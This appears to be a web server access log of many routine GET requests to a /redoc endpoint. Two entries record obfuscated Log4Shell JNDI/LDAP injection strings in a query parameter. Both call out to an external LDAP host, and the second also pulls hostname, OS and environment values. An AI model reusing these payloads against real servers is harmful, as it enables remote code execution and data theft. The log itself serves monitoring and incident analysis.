+2026-04-03 13:34:52 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:34:53 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:53 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:34:53 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:53 - root - INFO - Response: 200 user_id=n/a processing_time=0.0044s
+2026-04-03 13:34:54 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:54 - root - INFO - Response: 200 user_id=n/a processing_time=0.0007s
+2026-04-03 13:34:54 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:54 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:34:55 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:55 - root - INFO - Response: 200 user_id=n/a processing_time=0.0050s
+2026-04-03 13:34:56 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:56 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:34:56 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:56 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:34:57 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:57 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:34:57 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:57 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:34:58 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:58 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:34:58 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:58 - root - INFO - Response: 200 user_id=n/a processing_time=0.0010s
+2026-04-03 13:34:59 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:59 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:34:59 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:34:59 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:00 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:00 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:01 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:01 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:03 - root - INFO - Request: GET http://4.242.57.122/redoc?cx=$%7B$%7B:-j%7D$%7B:-n%7D$%7B:-d%7D$%7B:-i%7D:$%7B:-l%7D$%7B:-d%7D$%7B:-a%7D$%7B:-p%7D://35.193.186.77:80/dn=gAAAAABpz8IFO9phhdsNQaseYD_BRwqO45Bp1sbL_3Qf2M8fU0VXUyMSIfvL84mR9kcACVLOp-mnz0F0izHLPIpPdrgTEMJjbBGVeUkmXOZSE8J7FUUT2PJlNj2Hl_oy9wRp0SwzxokJ5ZGHP_jhjzNjzUx-kq1HkRaBNz8d12Fx-7XXb7VEG-elT1xNxQLSjGOUFXZsuOAwdmiopiHwzniGtx_HYBQCEkcH0itVpFBI0Lf13yUwqwNsHfe4TwLVCpvpuClzmkUp4kY5qA7RaT8j4GyisSQaczMn2p1KTmO_Bayg33wJvD1jtWRH6y-Yl6vYtFD-dKsWt-mY9ahMSt5TOxMuVdBLG4aAuS4Hs6iPa14v1v_fiSMIH_7F5SI6U6wJZm0xh3kwnY6sV9rdEdahAC0z6qFj7hL7wGd3q9vER1Uwr08xhRKroHNmg0b-nJJFOmWYLSbjkpyrRTTSzu_LIvEICj-fSrDASTtNzMXyz5eWH4i-3m9WiUI5x3OQQNMq6P2sHCIR3tlGzxvxsZyj9WfO6EmA1ooAckUdPBDl-6WQfsGE__uzxrcc85xE-n12eGBkLcnTmiV2M4DOhtOwwFNKRRwhFU5otjWdSsGeKz9OG0vFm2tLBmW50vqrkidmoeJBsXaV7V5tYoyH0LOlAZ_S6lhQUKrl1Ja2Fx3dNWSIt8xjp-jRNG46KIv_cpef_0PmHqtSstuNAmpPpQZ_q0GSM9HqBfgyqJaa5mhQpsCjRUjDinCKNbLo9dgaHSNp-MbtOIXoJB9hZgk-QWreYP6CMgXPoQsJMoN4FHHYI7emfOuIPjnsGSb_DwF1pOHslGPYtVHjyRbU1f4DPwaOuyXN1XXwzApkAKXtrrxMTbd9SFHy6ivT3o1msLBLbU8Y7Z-YuzNy-IvuoH9WMTUK_CPvxLwZbxT-wd6ko2jCCuoUpkmEN4iQJo5y6c-AthpJovsP9J4FNvNmkP8gpp-8D7H0iJKCfDWWSPTvfGPFRzgxFRt8AjHywQZUXR4WP4AZ_czk7HNaqtKmv6Sw0pgBIZ2CucBoJQ7imvRhBR-AFA8Ic7V53C1g6A3ctq7PyVzk5DSEL7_8qhnGxMyKPHL_auiZdPBApPPYAJM9QTYAoVoe4fkqbSFGYqyTbHbp13AemrlzBOrKngiouVD2b5vTimcJmdG9OB1S61ysS686Ybwhp27VR9e6dLJPi5yPsdBGkIo26nphIXuhcGosH3RFC4t4hyqrQcQgXTK3a_Ll-5vECxXEA-r75dxRqGrzBBdnfGUtOQ5TjtcjxCuikmlrk6OxTrayALSwo1KVOiwOcbjOB2fuKQJZli47fcI4gExlBmjdm2Kl6zMTzNgQ0d7qRxTm31x9gU0YSCjairgyJ_AFz5ohX8BBBpLgabqjxn7JUKXfYTN-JKUxiXF137XNTIMgET4kY8db2SWa-3JSpySpRcb7jDFDdeRbjcxJV8rgjuYTY2Ap8S9xGWxBu-NvRlAxsqomUiYWNbJhe4tTzpgaoxs_QdjzBYo7A5zvaSkheKxXrtZXAtRqlEc4MZDWlaIbnTfXHZX3DszSpT0ON1Ofu5OGc-Tx3_z-FhCL5x3YzXBCy1moJSvi6GOkQ268WFKQG1vr5-K7N2yBKe6qYljPVU_PPYp5T-yva0HmC3SUUJiwz2jjBuYCcmlsknOg_NgQl9YNp51kvJsdnm9K0RaUlK9LeomO8LPZgNTpoVObu1QC3fIPRPhHFNMCrAHe9yV2mDmQIO6OwPCllcjqLkK5sNGWi6_Ibn5hRjWPcpT9V2OMH6kbU9v3Aweu9CsCn5Jt2JaugfXq30T_MwKzvaNd-BknEY252mOdOC3ESF1GpWW-ET2MHMZq87NAn5A-EeE_5RCr19CUmtyYr48O-J0yuM8pQVQ3G3-tR0O1gnwSZrWTOoCmRr768unQoiFog6hABjSiM5rG19wq8KAd4t8mfzNADFmDa0kqdlRZu82NdTdu2FisHPvd3SvaM1gB4gx6fLjCAj-M0CuBpYkbV9hGShes-iKqr3C8Rs3FJG6JYcg0b1jcpz-wLjxn7Vw960EhK0_dn1IHIXmSa-giKq1vg_yjsVMZpYBaUjgsyZtmtF17rb2z1yYsmvbHogPkpbT-9llCX78Vwu6SW01be02mMcnvZGjmWqlBVsUqbF7iWPa-v3jEPZiTnBYPWXujgqMOkOO4RLTpAKeTYFLvo-r98n0UejW9-hbNVE5z3PxO5B1oCFCQsSZ5QVF9kzIhz-saNmuDHrbT8rsBETkDCkvvViQ5k5juDmh-RP0dVnc_kjuJREHRPM3lUGftuQ_dFpz9Yt-gd2K1CHOc5YZndfOSrJsvoaO52opePQkXvai1lEyuhMfK8Ux6QOsFAEWmyuCk7W6gCWfSVNMMp8lPpuQ_Ucb9xAc=%7D user_id=n/a
+2026-04-03 13:35:03 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:03 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:03 - root - INFO - Response: 200 user_id=n/a processing_time=0.0011s
+2026-04-03 13:35:04 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:04 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:04 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:04 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:05 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:05 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:05 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:05 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:06 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:06 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:06 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:06 - root - INFO - Response: 200 user_id=n/a processing_time=0.0010s
+2026-04-03 13:35:07 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:07 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:08 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:08 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:08 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:08 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:09 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:09 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:10 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:10 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:10 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:10 - root - INFO - Response: 200 user_id=n/a processing_time=0.0010s
+2026-04-03 13:35:11 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:11 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:11 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:11 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
+2026-04-03 13:35:12 - root - INFO - Request: GET http://4.242.57.122/redoc user_id=n/a
+2026-04-03 13:35:12 - root - INFO - Response: 200 user_id=n/a processing_time=0.0008s
+2026-04-03 13:35:13 - root - INFO - Request: GET http://4.242.57.122/redoc?cx=$%7B$%7B:-j%7D$%7B:-n%7D$%7B:-d%7D$%7B:-i%7D:$%7B:-l%7D$%7B:-d%7D$%7B:-a%7D$%7B:-p%7D://35.193.186.77:80/dn=gAAAAABpz8IQoFpiXG_SQk1y6vmOs1118CovqDOW5nSdnLHaC3RSiUKyYjohks_UgMUrvBqaOvdsf6FN2_CV0oUD17ZACuYpaIIlkcHHQnzXmWk_QmM7UIGFl71ZcMv1bHplZw0SrfM1I9yUei92miAyM46PfSrU2efmxX5BuoCMpCKlxM0rAXBS4IslMLvcjleR7_8MemTj3oEXStgPQNPn-cT25tSaBkd4zBwdV2e63eoZeivOvRhPEgNgbaq7IT0YQC4pX8aFWriI_wRixDlimIe7UQ0BWG-9YQD6zvLwq_6E8wSYHA9yoR7vbEsDGInXs85vzbn-bLKtHM7TZNQDt9wWzS7Glqx1P0i0t-FFp5_9WUrKC7zITr6HVUxmPISTQdtTc5hibCmU6odTsI5wJmSQmuBgTkkzj6uUqBSgVm4igj2bU96g8QbHRH_Md2TMEWoVCtL9qchBN33o0NIDBSvVJJkisWUmkMv_RddsEWa1HEPfBtgtrrM6x7zeBaVvZJIoy3MJ1v7b6eo-Fty1cWzJ5FAYTGFYEY-v5imE2RUVqPWLjky98-F-wY4xfPQ-AVjz-UoGgnUQ_gFeCwlmhDfHCoHtA4gtWLj5KIJMIfmt1cEV1taLHkmnZAGeQWaB1KwFv8AGHJKakzKDvXOkZ_YW1aVbPB57i2LwbG9IOR4wy-hu97SjnULxU8w7RM6JL3__l_AOmzBAW4ZFSxX93v6T6Zk5oht3sqmooULj07sfcujUjEwiGPe1WLdKNwBlLlNLd8KYG0-XqXCJ6mn5C6QsroUiMmuPrhzZLZCYoxYdTCJxWgxGwbPnFFh4uPHV_R7fbVqbAn1Yt7UHIxkENQEpfq0TBNJ7HWZl8ZPMBNcoVAQCmZ3Obj2MuifbenCNlwXLnt9bGDAXdBZju4mYnG3ahdMbxWejuMvLNDB5l03BeUSQmMvST3SKt5-6hP9NtttYWRAogaztFsL9WSXQMaZfDHLSznbDAjaBDsqSRYYjmmteawWuu1bMCCB0iIRJpi-rYH7WwlE7eXnuZsEuGseh2bLOAvpVotpOwh1q82S-6BDLnFuzMXF1TB4d--iFsd1mXaEEYs64SPOUVg2b4vzq_dxxRBTwJCdVfyf8WQ1yCrgFLeB5o-27d98yXkjgjLgjOv96f9-oflaBfniIh3Uc1A_29lfMANp8r-Nq88Nb1BbcNa32eZbGSLVGz96sV-mS8gmRi0gHC-6OmqiPJocT6Re76cHzNus59Nc0TcN6VLKuR4_Ug_Jovhydu8gSCJ71EXHB7LfQLFFEP4RT4PbpeXW74Lf5V3sRd2GbqJU76IT1FNgWzcrPw55tWTkbD812OuQOYzKE-MjdhSSKwDmYkllrqhu5ExOj7fC1fHDEciatI511JyBykIU4HawbqcZPvTopnmOhFwcRfxp5R_H4gbQnUTajGeJJGrUusd-1WgYqkoW5F9Je1Auh8El5uQy6XAwfs6Rx5qIz4r6WuYF8QQapgiZ3x1BAev7d8MTRIFa50zK9-x-nF26DyNdk4vJC30TeVx8Re7Kt7EJUnprFVBqe0X3XDfEx73C5b-7drg4F0tRX33UZOkpE5oylfntiDtJ4-GHEHBLCtfGl_LJ7TtxRY-UQA8agClejjEny6rB-qi9x3gURrXSFKoBu9ADC14VzsoTVWHXkaJ5JFrEh-ka2zX9UJhQwCkgj0BW-6k1Mbzx7JKK2-KiZqkLEl548nrEGQylWjotmfxZcwIYu0gVeRjeDgtZshY6jNPjcAd6GFYDNfgfO-k45hEoCkAy4dIrP37pcNDax4qMUYQCTaSOxD4_1Ih1dO6C1ndAksRbkY2o9f2JyL5SvIkPvHfiOy81YTEh-3KpAaeE0DRJ5pDfHMTFfYS5EpfYIY92GTaYxJZon7Hyj6AZZXaG7o6WhcO74n5-0N0DdCGeyz0rMzC3Po54b4eXOXMdcLttINFytP5vtW5YMI5k4yR791zo3XVxsnzbdXjEwscIE3pFzfud1ApmhkqHucF_I403ZidnZWiergIsBoa8iWr-XcAboDPEE-PH-bkkm6RzqQCjg7I7Yhgt9sBQB_I_aNY2N0dau0WFI90NuSNza8Z1zrAKYJtvcoZ3PZcTkddxm7KZVUs_oDH0zRCazKuQNXEXcFAKALuPQbZLSPcg1ZLcDgbd1WMbj0j4vitP0Nnfb-OVVJFgNZ2_Y2ABqPa_N3eJB35KlexPEtqGn6JthVsxPpQFw0-Sk_CFcoeHDlpDTEA3iMhWE16L-v4JDzCfX7IA9WRNNGHbCPDRPR_UiVmWf3R9j1zE_T6dsnLi0ZANwKBC5bbUjf8JQEqzemifqmlOnSAV2rHIi1zUdxhZqZk3tbuZwvqNdRO4AlSlX7HT8wtwqolhhoVJZBW01FDqFeuyxNstZR4Q=,cn='$%7BhostName%7D',ou='$%7Bjava:os%7D',ca1='$%7BENV:HOME:-Non%7D',ca2='$%7Blog4j:configParentLocation%7D',wca2='$%7BENV:HOMEPATH:-Non%7D'%7D user_id=n/a
+2026-04-03 13:35:13 - root - INFO - Response: 200 user_id=n/a processing_time=0.0009s
